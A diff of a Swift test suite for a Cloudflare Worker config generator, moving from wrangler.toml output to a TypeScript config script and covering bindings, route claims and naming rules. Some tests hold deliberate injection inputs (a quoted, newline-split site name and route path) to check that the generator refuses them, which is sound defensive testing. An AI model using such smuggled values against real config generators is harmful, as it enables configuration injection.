@@ -38,184 +38,179 @@ private let solidOidcWorker = worker(WorkerComposition.solidOidcWorkerID, d1: tr
 private let solidPodWorker = worker(WorkerComposition.solidPodWorkerID, d1: false, kv: false, r2: true)
 private let webdavWorker = worker(WorkerComposition.webdavWorkerID, d1: false, kv: false, r2: true)
 
+private extension WorkerComposition.Composition {
+    /// The static site's `cloudflare.config.ts`, with `"unset"` for a D1 or KV ID that isn't there yet.
+    func script() throws -> String {
+        var worker = try #require(staticSiteWorker)
+        worker.bindings.env = worker.bindings.env.map { entry in
+            switch entry.binding {
+            case .d1(let name, nil): .init(name: entry.name, binding: .d1(databaseName: name, id: "unset"))
+            case .kv(nil): .init(name: entry.name, binding: .kv(id: "unset"))
+            default: entry
+            }
+        }
+        return try CloudflareConfigScript.render(worker)
+    }
+}
+
 @Suite("WorkerComposition")
 struct WorkerCompositionTests {
-    @Test("generates wrangler.toml with static assets and no social features")
+    @Test("composes static assets and no social features")
     func staticOnly() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: []
-        ).toml
-        #expect(toml.contains("name = \"my-site\""))
-        #expect(toml.contains("[assets]"))
-        #expect(toml.contains("directory = \"dist\""))
-        #expect(!toml.contains("[[d1_databases]]"))
+        ).script()
+        #expect(script.contains("    name: \"my-site\""))
+        #expect(!script.contains("entrypoint:"))
+        #expect(!script.contains("bindings.d1("))
     }
 
     @Test("mcpEnabled alone composes a Worker on an otherwise static-only site and claims /mcp")
     func mcpEnabledComposesWorker() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: [],
             mcpEnabled: true
-        ).toml
-        #expect(toml.contains("main = \"worker/worker.ts\""))
-        #expect(toml.contains("binding = \"ASSETS\""))
-        #expect(toml.contains("run_worker_first = [\"/mcp\"]"))
+        ).script()
+        #expect(script.contains("entrypoint: \"../../worker/worker.ts\""))
+        #expect(script.contains("ASSETS: bindings.assets("))
+        #expect(script.contains("runWorkerFirst: [\"/mcp\"]"))
     }
 
     @Test("mcpEnabled false on an otherwise static-only site composes no Worker")
     func mcpDisabledStaysStatic() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: []).toml
-        #expect(!toml.contains("main = \"worker/worker.ts\""))
-        #expect(!toml.contains("run_worker_first"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: []).script()
+        #expect(!script.contains("entrypoint: \"../../worker/worker.ts\""))
+        #expect(!script.contains("runWorkerFirst"))
     }
 
-    @Test("generates wrangler.toml with webmention + indieauth (D1 + KV yes, R2 no)")
+    @Test("composes webmention + indieauth (D1 + KV yes, R2 no)")
     func withSocialFeatures() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: [genericD1KVWorker, indieauthWorker]
-        ).toml
-        #expect(toml.contains("name = \"my-site\""))
-        #expect(toml.contains("[assets]"))
-        #expect(toml.contains("[[d1_databases]]"))
-        #expect(toml.contains("binding = \"DB\""))
-        #expect(toml.contains("binding = \"AUTH_DB\""))
-        #expect(toml.contains("migrations_dir = \"worker/migrations\""))
-        #expect(toml.contains("[[kv_namespaces]]"))
-        #expect(toml.contains("binding = \"SOCIAL_KV\""))
-        #expect(toml.contains("binding = \"ASSETS\""))
-        // No route claims → no run_worker_first at all (#746): unclaimed paths stay asset-first,
+        ).script()
+        #expect(script.contains("    name: \"my-site\""))
+        #expect(script.contains("bindings.d1("))
+        #expect(script.contains(" DB: bindings.d1("))
+        #expect(script.contains(" AUTH_DB: bindings.d1("))
+        #expect(script.contains("bindings.kv("))
+        #expect(script.contains("SOCIAL_KV: bindings.kv("))
+        #expect(script.contains("ASSETS: bindings.assets("))
+        // No route claims → no runWorkerFirst at all (#746): unclaimed paths stay asset-first,
         // and the worker still receives its endpoints via Cloudflare's asset-miss fallback.
-        #expect(!toml.contains("run_worker_first"))
-        #expect(toml.contains("# Secrets required for IndieAuth (set with `wrangler secret put <NAME>`):"))
-        #expect(toml.contains("# TOKEN_SIGNING_KEY, INDIEAUTH_OWNER_PASSWORD"))
-        #expect(!toml.contains("[secrets]"))
-        #expect(toml.contains("[observability]"))
-        #expect(!toml.contains("[[r2_buckets]]"))
+        #expect(!script.contains("runWorkerFirst"))
+        #expect(script.contains("observability: {"))
+        #expect(!script.contains("bindings.r2("))
     }
 
-    @Test("generates wrangler.toml with V-2 workers (D1 yes, R2 no — micropub is V-3)")
+    @Test("composes V-2 workers (D1 yes, R2 no — micropub is V-3)")
     func v2Features() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: v2Workers
-        ).toml
-        #expect(toml.contains("[[d1_databases]]"))
-        #expect(toml.contains("[[kv_namespaces]]"))
-        #expect(!toml.contains("[[r2_buckets]]"))
+        ).script()
+        #expect(script.contains("bindings.d1("))
+        #expect(script.contains("bindings.kv("))
+        #expect(!script.contains("bindings.r2("))
     }
 
-    @Test("generates wrangler.toml with V-3 workers (D1 + R2 — micropub needs media)")
+    @Test("composes V-3 workers (D1 + R2 — micropub needs media)")
     func v3Features() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: v3Workers
-        ).toml
-        #expect(toml.contains("[[d1_databases]]"))
-        #expect(toml.contains("[[kv_namespaces]]"))
-        #expect(toml.contains("[[r2_buckets]]"))
-        #expect(toml.contains("binding = \"MEDIA\""))
+        ).script()
+        #expect(script.contains("bindings.d1("))
+        #expect(script.contains("bindings.kv("))
+        #expect(script.contains("bindings.r2("))
+        #expect(script.contains("MEDIA: bindings.r2("))
     }
 
-    @Test("writes provisioned Cloudflare resource ids into wrangler.toml")
+    @Test("writes provisioned Cloudflare resource ids into the Worker config")
     func provisionedResources() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: v3Workers,
             resources: .init(d1DatabaseID: "d1-id", kvNamespaceID: "kv-id", r2BucketName: "custom-media")
-        ).toml
+        ).script()
 
-        #expect(toml.contains("database_id = \"d1-id\""))
-        #expect(toml.contains("id = \"kv-id\""))
-        #expect(toml.contains("bucket_name = \"custom-media\""))
+        #expect(script.contains("id: \"d1-id\""))
+        #expect(script.contains("bindings.kv({ id: \"kv-id\" })"))
+        #expect(script.contains("bindings.r2({ name: \"custom-media\" })"))
     }
 
-    @Test("rejects site names containing TOML-unsafe characters")
+    @Test("rejects site names containing unsafe characters")
     func rejectsInvalidSiteName() {
         #expect(throws: WorkerComposition.ConfigError.self) {
-            try WorkerComposition.generateWranglerToml(
+            try WorkerComposition.compose(
                 siteName: "my\"site\ninjected",
                 workers: []
             )
         }
     }
 
-    // MARK: - wrangler naming rules (#1750)
+    // MARK: - Cloudflare's naming rules (#1750)
 
-    /// Mirrors the two wrangler config-validation rules that crash-looped every local
-    /// `wrangler dev` session on a UUID-identified site (#1750): `name` must be lowercase
-    /// alphanumerics/underscores/dashes, and every `bucket_name` must be lowercase
-    /// alphanumerics/hyphens, 3–63 characters, starting and ending alphanumeric. Written
-    /// independently of `WorkerSiteName`'s own validators so this test checks the *generated
-    /// TOML*, not that the generator agrees with itself.
-    private func wranglerNamingProblems(in toml: String) -> [String] {
-        var problems: [String] = []
-        // Only the top-level `name` is the Worker name; once a `[table]` header has been seen, a
-        // `name = "…"` key is a binding name (e.g. a Durable Object's `name = "POD"`), which
-        // wrangler does not hold to the lowercase rule.
-        var inTable = false
-        for line in toml.split(separator: "\n") {
-            if line.hasPrefix("[") { inTable = true }
-            if !inTable, line.hasPrefix("name = \""), let value = quotedValue(String(line)) {
-                if value.range(of: #"^[a-z0-9_][a-z0-9_-]*$"#, options: .regularExpression) == nil {
-                    problems.append("name \"\(value)\" is not lowercase alphanumeric with dashes")
-                }
-            }
-            if line.hasPrefix("bucket_name = \""), let value = quotedValue(String(line)) {
-                if value.range(of: #"^[a-z0-9][a-z0-9-]{1,61}[a-z0-9]$"#, options: .regularExpression) == nil {
-                    problems.append("bucket_name \"\(value)\" violates the R2 bucket-name rule")
-                }
+    /// Mirrors Cloudflare's two rules that stopped every local Worker session on a UUID-identified
+    /// site (#1750): the Worker's name must be lowercase alphanumerics/underscores/dashes, and every
+    /// bucket name lowercase alphanumerics/hyphens, 3–63 characters, starting and ending
+    /// alphanumeric. Written independently of `WorkerSiteName`'s own validators so this test checks
+    /// the *generated file*, not that the generator agrees with itself.
+    private func namingProblems(in script: String) -> [String] {
+        [
+            (#"\n    name: "([^"]*)","#, #"^[a-z0-9_][a-z0-9_-]*$"#),
+            (#"bindings\.r2\(\{ name: "([^"]*)" "#, #"^[a-z0-9][a-z0-9-]{1,61}[a-z0-9]$"#),
+        ].flatMap { pattern, rule in
+            let names = (try? NSRegularExpression(pattern: pattern))?
+                .matches(in: script, range: NSRange(script.startIndex..., in: script))
+                .compactMap { Range($0.range(at: 1), in: script).map { String(script[$0]) } } ?? []
+            return names.isEmpty ? ["nothing matches \(pattern)"] : names.filter {
+                $0.range(of: rule, options: .regularExpression) == nil
             }
         }
-        return problems
     }
 
-    private func quotedValue(_ line: String) -> String? {
-        guard let open = line.firstIndex(of: "\""), let close = line.lastIndex(of: "\""), open < close else { return nil }
-        return String(line[line.index(after: open)..<close])
-    }
-
-    @Test("a raw uppercase UUID site id is refused up front instead of reaching wrangler (#1750)")
+    @Test("a raw uppercase UUID site id is refused up front (#1750)")
     func rejectsRawUUIDSiteID() {
         #expect(throws: WorkerComposition.ConfigError.self) {
-            try WorkerComposition.generateWranglerToml(
+            try WorkerComposition.compose(
                 siteName: "F0EF6A17-9948-4157-98CE-A6D8234BA0AF",
                 workers: [solidPodWorker]
             )
         }
     }
 
-    @Test("a UUID site id run through WorkerSiteName generates a config wrangler's name and bucket rules accept (#1750)")
-    func derivedUUIDSiteNamePassesWranglerRules() throws {
+    @Test("a UUID site id run through WorkerSiteName generates names that Cloudflare's rules accept (#1750)")
+    func derivedUUIDSiteNamePassesNamingRules() throws {
         let siteName = WorkerSiteName.derive(from: "F0EF6A17-9948-4157-98CE-A6D8234BA0AF")
         // solid-pod (BLOBS) + micropub (MEDIA) exercise both derived-bucket emission sites; the
         // rest of v3 covers the D1/queue names alongside.
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: siteName,
             workers: v3Workers + [solidPodWorker, webdavWorker]
-        ).toml
-        #expect(toml.contains("name = \"f0ef6a17-9948-4157-98ce-a6d8234ba0af\""))
-        #expect(toml.contains("bucket_name = \"f0ef6a17-9948-4157-98ce-a6d8234ba0af-pod-blobs\""))
-        #expect(toml.contains("bucket_name = \"f0ef6a17-9948-4157-98ce-a6d8234ba0af-media\""))
-        #expect(wranglerNamingProblems(in: toml).isEmpty, "\(wranglerNamingProblems(in: toml))")
+        ).script()
+        #expect(script.contains("    name: \"f0ef6a17-9948-4157-98ce-a6d8234ba0af\""))
+        #expect(script.contains("bindings.r2({ name: \"f0ef6a17-9948-4157-98ce-a6d8234ba0af-pod-blobs\" })"))
+        #expect(script.contains("bindings.r2({ name: \"f0ef6a17-9948-4157-98ce-a6d8234ba0af-media\" })"))
+        #expect(namingProblems(in: script).isEmpty, "\(namingProblems(in: script))")
     }
 
-    @Test("the longest allowed derived name still yields wrangler-valid bucket names")
-    func maxLengthDerivedNamePassesWranglerRules() throws {
+    @Test("the longest allowed derived name still yields valid bucket names")
+    func maxLengthDerivedNamePassesNamingRules() throws {
         let siteName = WorkerSiteName.derive(from: String(repeating: "x", count: 200))
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: siteName,
             workers: [micropubWorker, solidPodWorker]
-        ).toml
-        #expect(wranglerNamingProblems(in: toml).isEmpty, "\(wranglerNamingProblems(in: toml))")
+        ).script()
+        #expect(namingProblems(in: script).isEmpty, "\(namingProblems(in: script))")
     }
 
-    @Test("a provisioned R2 bucket name that breaks wrangler's rule is refused")
+    @Test("a provisioned R2 bucket name that breaks Cloudflare's rule is refused")
     func rejectsInvalidProvisionedBucketName() {
         #expect(throws: WorkerComposition.ConfigError.self) {
-            try WorkerComposition.generateWranglerToml(
+            try WorkerComposition.compose(
                 siteName: "my-site",
                 workers: [micropubWorker],
                 resources: .init(r2BucketName: "Bad_Bucket")
@@ -223,82 +218,81 @@ struct WorkerCompositionTests {
         }
     }
 
-    @Test("a mixed-case site name is refused even though it is TOML-safe (wrangler requires lowercase)")
+    @Test("a mixed-case site name is refused (Cloudflare requires lowercase)")
     func rejectsMixedCaseSiteName() {
         #expect(throws: WorkerComposition.ConfigError.self) {
-            try WorkerComposition.generateWranglerToml(siteName: "MySite", workers: [])
+            try WorkerComposition.compose(siteName: "MySite", workers: [])
         }
     }
 
-    @Test("inboxCaptureEnabled adds an INBOX_KV binding and uncomments main even with no @dwk/* workers")
+    @Test("inboxCaptureEnabled adds an INBOX_KV binding and names the Worker's code even with no @dwk/* workers")
     func inboxCaptureAddsKVBinding() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [], inboxCaptureEnabled: true).toml
-        #expect(toml.contains("main = \"worker/worker.ts\""))
-        #expect(toml.contains("binding = \"INBOX_KV\""))
-        #expect(toml.contains("id = \"\"  # filled by provisioning"))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [], inboxCaptureEnabled: true).script()
+        #expect(script.contains("entrypoint: \"../../worker/worker.ts\""))
+        #expect(script.contains("INBOX_KV: bindings.kv("))
     }
 
     @Test("inboxCaptureEnabled fills the provisioned namespace id when given")
     func inboxCaptureFillsProvisionedID() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [], inboxCaptureEnabled: true, inboxKVNamespaceID: "abc123").toml
-        #expect(toml.contains("id = \"abc123\""))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [], inboxCaptureEnabled: true, inboxKVNamespaceID: "abc123").script()
+        #expect(script.contains("INBOX_KV: bindings.kv({ id: \"abc123\" })"))
     }
 
     @Test("inboxCaptureEnabled false omits the INBOX_KV binding")
     func inboxCaptureDisabledOmitsBinding() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: []).toml
-        #expect(!toml.contains("INBOX_KV"))
-        #expect(!toml.contains("main ="))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: []).script()
+        #expect(!script.contains("INBOX_KV"))
+        #expect(!script.contains("entrypoint:"))
     }
 
     // MARK: - inbox forwarding (#1570)
 
-    @Test("inboxCaptureEnabled + a plausible inboxForwardEmail emits a send_email binding and var")
+    @Test("inboxCaptureEnabled + a plausible inboxForwardEmail emits a sendEmail binding and var")
     func inboxForwardingEmitsSendEmailBinding() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [], inboxCaptureEnabled: true, inboxForwardEmail: "owner@example.com").toml
-        #expect(toml.contains("[[send_email]]"))
-        #expect(toml.contains("name = \"SEND_EMAIL\""))
-        #expect(toml.contains("destination_address = \"owner@example.com\""))
-        #expect(toml.contains("INBOX_FORWARD_EMAIL = \"owner@example.com\""))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [], inboxCaptureEnabled: true, inboxForwardEmail: "owner@example.com").script()
+        #expect(script.contains("bindings.sendEmail("))
+        #expect(script.contains("SEND_EMAIL: bindings.sendEmail("))
+        #expect(script.contains("destinationAddress: \"owner@example.com\""))
+        #expect(script.contains("INBOX_FORWARD_EMAIL: bindings.text(\"owner@example.com\")"))
     }
 
-    @Test("inboxForwardEmail nil omits the send_email binding and var")
+    @Test("inboxForwardEmail nil omits the sendEmail binding and var")
     func inboxForwardingOmittedWithoutEmail() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [], inboxCaptureEnabled: true).toml
-        #expect(!toml.contains("send_email"))
-        #expect(!toml.contains("INBOX_FORWARD_EMAIL"))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [], inboxCaptureEnabled: true).script()
+        #expect(!script.contains("sendEmail"))
+        #expect(!script.contains("INBOX_FORWARD_EMAIL"))
     }
 
     @Test("inboxForwardEmail is ignored when inboxCaptureEnabled is false")
     func inboxForwardingIgnoredWhenCaptureDisabled() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [], inboxForwardEmail: "owner@example.com").toml
-        #expect(!toml.contains("send_email"))
-        #expect(!toml.contains("INBOX_FORWARD_EMAIL"))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [], inboxForwardEmail: "owner@example.com").script()
+        #expect(!script.contains("sendEmail"))
+        #expect(!script.contains("INBOX_FORWARD_EMAIL"))
     }
 
-    @Test("an implausible inboxForwardEmail (no @) omits the send_email binding and var")
+    @Test("an implausible inboxForwardEmail (no @) omits the sendEmail binding and var")
     func inboxForwardingOmittedForImplausibleEmail() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [], inboxCaptureEnabled: true, inboxForwardEmail: "not-an-email").toml
-        #expect(!toml.contains("send_email"))
-        #expect(!toml.contains("INBOX_FORWARD_EMAIL"))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [], inboxCaptureEnabled: true, inboxForwardEmail: "not-an-email").script()
+        #expect(!script.contains("sendEmail"))
+        #expect(!script.contains("INBOX_FORWARD_EMAIL"))
     }
 
-    @Test("a TOML-unsafe inboxForwardEmail (embedded quote) omits the send_email binding and var")
+    @Test("a unsafe inboxForwardEmail (embedded quote) omits the sendEmail binding and var")
     func inboxForwardingOmittedForUnsafeEmail() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [], inboxCaptureEnabled: true,
-            inboxForwardEmail: "owner\"@example.com").toml
-        #expect(!toml.contains("send_email"))
-        #expect(!toml.contains("INBOX_FORWARD_EMAIL"))
+            inboxForwardEmail: "owner\"@example.com").script()
+        #expect(!script.contains("sendEmail"))
+        #expect(!script.contains("INBOX_FORWARD_EMAIL"))
     }
 
-    @Test("route claims emit deterministic, sorted, deduplicated run_worker_first entries")
+    @Test("route claims emit deterministic, sorted, deduplicated runWorkerFirst entries")
     func selectiveRunWorkerFirst() throws {
         let claims = [
             WorkerRouteClaim(path: "/token", match: .exact, methods: ["POST"], handler: "indieauth"),
@@ -308,30 +302,30 @@ struct WorkerCompositionTests {
                 path: "/.well-known/acme-challenge", match: .prefix, methods: ["GET"], handler: "acme",
                 specificationURL: URL(string: "https://www.rfc-editor.org/rfc/rfc8555")),
         ]
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [indieauthWorker], routeClaims: claims).toml
-        #expect(toml.contains(
-            #"run_worker_first = ["/.well-known/acme-challenge", "/.well-known/acme-challenge/*", "/authorize", "/token"]"#
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [indieauthWorker], routeClaims: claims).script()
+        #expect(script.contains(
+            #"runWorkerFirst: ["/.well-known/acme-challenge", "/.well-known/acme-challenge/*", "/authorize", "/token"]"#
         ))
         // Regeneration is byte-stable regardless of claim order.
-        let regenerated = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [indieauthWorker], routeClaims: claims.reversed()).toml
-        #expect(toml == regenerated)
+        let regenerated = try WorkerComposition.compose(
+            siteName: "my-site", workers: [indieauthWorker], routeClaims: claims.reversed()).script()
+        #expect(script == regenerated)
     }
 
-    @Test("run_worker_first is omitted entirely when there are no active dynamic routes")
+    @Test("runWorkerFirst is omitted entirely when there are no active dynamic routes")
     func omitsRunWorkerFirstWithoutClaims() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [genericD1KVWorker, indieauthWorker]).toml
-        #expect(!toml.contains("run_worker_first"))
-        #expect(toml.contains("binding = \"ASSETS\""))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [genericD1KVWorker, indieauthWorker]).script()
+        #expect(!script.contains("runWorkerFirst"))
+        #expect(script.contains("ASSETS: bindings.assets("))
     }
 
     @Test("inbox capture claims /inbox as a worker-first route")
     func inboxCaptureClaimsRoute() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [], inboxCaptureEnabled: true).toml
-        #expect(toml.contains(#"run_worker_first = ["/inbox"]"#))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [], inboxCaptureEnabled: true).script()
+        #expect(script.contains(#"runWorkerFirst: ["/inbox"]"#))
     }
 
     @Test("withCatalogClaims leaves claims untouched on a static-only site (#1659)")
@@ -348,28 +342,28 @@ struct WorkerCompositionTests {
         #expect(result.map(\.claim) == [WorkerComposition.apiCatalogRouteClaim, WorkerComposition.aiCatalogRouteClaim])
     }
 
-    @Test("the catalog claims reach run_worker_first via generateWranglerToml (#1659, #1661)")
+    @Test("the catalog claims reach runWorkerFirst via compose (#1659, #1661)")
     func catalogClaimsReachRunWorkerFirst() throws {
         let owned = WorkerRouteClaims.wellKnownClaims(
             WorkerComposition.withCatalogClaims([], workers: [indieauthWorker]))
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [indieauthWorker], routeClaims: owned.map(\.claim)).toml
-        #expect(toml.contains(#""/.well-known/api-catalog""#))
-        #expect(toml.contains(#""/.well-known/ai-catalog.json""#))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [indieauthWorker], routeClaims: owned.map(\.claim)).script()
+        #expect(script.contains(#""/.well-known/api-catalog""#))
+        #expect(script.contains(#""/.well-known/ai-catalog.json""#))
     }
 
-    @Test("static-only sites emit no run_worker_first")
+    @Test("static-only sites emit no runWorkerFirst")
     func staticOnlyOmitsRunWorkerFirst() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: []).toml
-        #expect(!toml.contains("run_worker_first"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: []).script()
+        #expect(!script.contains("runWorkerFirst"))
     }
 
-    @Test("an unvalidated route claim path is refused, not interpolated into TOML")
+    @Test("an unvalidated route claim path is refused, not written")
     func rejectsInvalidRouteClaim() {
         let hostile = WorkerRouteClaim(
             path: "/a\"]\ninjected = true", match: .exact, methods: ["GET"], handler: "x")
         #expect(throws: WorkerComposition.ConfigError.self) {
-            try WorkerComposition.generateWranglerToml(
+            try WorkerComposition.compose(
                 siteName: "my-site", workers: [indieauthWorker], routeClaims: [hostile])
         }
     }
@@ -380,314 +374,299 @@ struct WorkerCompositionTests {
         let headOnly = WorkerRouteClaim(
             path: "/status", match: .exact, methods: ["HEAD"], handler: "x")
         #expect(throws: WorkerComposition.ConfigError.self) {
-            try WorkerComposition.generateWranglerToml(
+            try WorkerComposition.compose(
                 siteName: "my-site", workers: [indieauthWorker], routeClaims: [headOnly])
         }
     }
 
     @Test("webmention receive adds a WEBMENTION_INBOX D1 binding on the shared database")
     func webmentionAddsInboxBinding() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: [webmentionWorker],
             resources: .init(d1DatabaseID: "d1-id")
-        ).toml
-        #expect(toml.contains("binding = \"WEBMENTION_INBOX\""))
-        #expect(toml.contains("database_id = \"d1-id\""))
+        ).script()
+        #expect(script.contains(" WEBMENTION_INBOX: bindings.d1("))
+        #expect(script.contains("id: \"d1-id\""))
     }
 
     @Test("no webmention worker means no WEBMENTION_INBOX binding")
     func noWebmentionOmitsInboxBinding() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [indieauthWorker]).toml
-        #expect(!toml.contains("WEBMENTION_INBOX"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [indieauthWorker]).script()
+        #expect(!script.contains("WEBMENTION_INBOX"))
     }
 
     @Test("webmention receive adds queue producer/consumer blocks")
     func webmentionAddsQueueBlocks() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: [webmentionWorker],
             resources: .init(queueName: "my-site-webmention")
-        ).toml
-        #expect(toml.contains("[[queues.producers]]"))
-        #expect(toml.contains("[[queues.consumers]]"))
-        #expect(toml.contains("queue = \"my-site-webmention\""))
-        #expect(toml.contains("binding = \"WEBMENTION_QUEUE\""))
+        ).script()
+        #expect(script.contains("bindings.queue("))
+        #expect(script.contains("triggers.queue("))
+        #expect(script.contains("triggers.queue({ name: \"my-site-webmention\""))
+        #expect(script.contains("WEBMENTION_QUEUE: bindings.queue("))
     }
 
     @Test("webmention queue name defaults to a deterministic placeholder before provisioning")
     func webmentionQueueDefaultsUnprovisioned() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [webmentionWorker]).toml
-        #expect(toml.contains("queue = \"my-site-webmention\""))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [webmentionWorker]).script()
+        #expect(script.contains("triggers.queue({ name: \"my-site-webmention\""))
     }
 
     @Test("websub adds a WEBSUB_DB D1 binding on the shared database")
     func websubAddsStoreBinding() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: [websubWorker],
             resources: .init(d1DatabaseID: "d1-id")
-        ).toml
-        #expect(toml.contains("binding = \"WEBSUB_DB\""))
-        #expect(toml.contains("database_id = \"d1-id\""))
+        ).script()
+        #expect(script.contains(" WEBSUB_DB: bindings.d1("))
+        #expect(script.contains("id: \"d1-id\""))
     }
 
     @Test("no websub worker means no WEBSUB_DB binding or websub queue")
     func noWebsubOmitsHubBindings() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [webmentionWorker]).toml
-        #expect(!toml.contains("WEBSUB_DB"))
-        #expect(!toml.contains("WEBSUB_QUEUE"))
-        #expect(!toml.contains("my-site-websub"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [webmentionWorker]).script()
+        #expect(!script.contains("WEBSUB_DB"))
+        #expect(!script.contains("WEBSUB_QUEUE"))
+        #expect(!script.contains("my-site-websub"))
     }
 
     @Test("websub adds its own queue producer/consumer blocks, separate from webmention's")
     func websubAddsQueueBlocks() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: [webmentionWorker, websubWorker],
             resources: .init(queueName: "my-site-webmention", websubQueueName: "my-site-websub")
-        ).toml
-        #expect(toml.contains("binding = \"WEBMENTION_QUEUE\""))
-        #expect(toml.contains("queue = \"my-site-webmention\""))
-        #expect(toml.contains("binding = \"WEBSUB_QUEUE\""))
-        #expect(toml.contains("queue = \"my-site-websub\""))
+        ).script()
+        #expect(script.contains("WEBMENTION_QUEUE: bindings.queue("))
+        #expect(script.contains("triggers.queue({ name: \"my-site-webmention\""))
+        #expect(script.contains("WEBSUB_QUEUE: bindings.queue("))
+        #expect(script.contains("triggers.queue({ name: \"my-site-websub\""))
     }
 
     @Test("websub queue name defaults to a deterministic placeholder before provisioning")
     func websubQueueDefaultsUnprovisioned() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [websubWorker]).toml
-        #expect(toml.contains("queue = \"my-site-websub\""))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [websubWorker]).script()
+        #expect(script.contains("triggers.queue({ name: \"my-site-websub\""))
     }
 
     @Test("websub alone (no webmention) with a known site URL emits a SITE_URL var")
     func websubEmitsSiteURL() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [websubWorker], siteURL: "https://my-site.example").toml
-        #expect(toml.contains("[vars]"))
-        #expect(toml.contains("SITE_URL = \"https://my-site.example\""))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [websubWorker], siteURL: "https://my-site.example").script()
+        #expect(script.contains("SITE_URL: bindings.text(\"https://my-site.example\")"))
     }
 
     @Test("webmention receive with a known site URL emits a SITE_URL var")
     func webmentionEmitsSiteURL() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [webmentionWorker], siteURL: "https://my-site.example").toml
-        #expect(toml.contains("[vars]"))
-        #expect(toml.contains("SITE_URL = \"https://my-site.example\""))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [webmentionWorker], siteURL: "https://my-site.example").script()
+        #expect(script.contains("SITE_URL: bindings.text(\"https://my-site.example\")"))
     }
 
-    @Test("webmention receive with no known site URL omits the vars block")
+    @Test("webmention receive with no known site URL omits the var")
     func webmentionOmitsSiteURLWhenUnknown() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [webmentionWorker]).toml
-        #expect(!toml.contains("[vars]"))
-        #expect(!toml.contains("SITE_URL"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [webmentionWorker]).script()
+        #expect(!script.contains("bindings.text("))
+        #expect(!script.contains("SITE_URL"))
     }
 
     // MARK: - Microsub reader (V-4.3, #365)
 
     @Test("microsub adds a MICROSUB_DB D1 binding on the shared database")
     func microsubAddsStoreBinding() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: [microsubWorker],
             resources: .init(d1DatabaseID: "d1-id")
-        ).toml
-        #expect(toml.contains("binding = \"MICROSUB_DB\""))
-        #expect(toml.contains("database_id = \"d1-id\""))
+        ).script()
+        #expect(script.contains(" MICROSUB_DB: bindings.d1("))
+        #expect(script.contains("id: \"d1-id\""))
     }
 
     @Test("no microsub worker means no MICROSUB_DB binding or microsub queue")
     func noMicrosubOmitsReaderBindings() throws {
